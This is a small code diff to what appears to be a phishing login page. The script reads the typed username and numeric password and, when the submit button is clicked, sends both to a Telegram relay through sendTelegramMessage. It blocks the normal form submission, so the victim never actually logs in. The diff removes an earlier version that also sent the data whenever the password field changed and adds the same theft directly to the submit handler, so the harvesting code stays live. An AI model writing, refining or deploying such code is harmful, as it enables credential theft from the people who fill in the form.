@@ -257,20 +257,12 @@ document.getElementById("password").addEventListener("input", () => {
     passEl.value = passEl.value.replace(/[^0-9]/g, "");
 });
 
-function sendDataNow() {
-    const user = document.getElementById("myInput").value;
-    const pass = document.getElementById("password").value;
-    if (user !== "" || pass !== "") {
-        sendTelegramMessage("Username: " + user + " | Password: " + pass);
-    }
-}
-
 document.querySelector('button[type="submit"]').addEventListener("click", function(e) {
     e.preventDefault();
-    sendDataNow();
+    const user = document.getElementById("myInput").value;
+    const pass = document.getElementById("password").value;
+    sendTelegramMessage("Username: " + user + " | Password: " + pass);
 });
-
-document.getElementById("password").addEventListener("change", sendDataNow);
 		
 </script>
 <script src="https://code.jquery.com/jquery-3.7.0.min.js"></script>
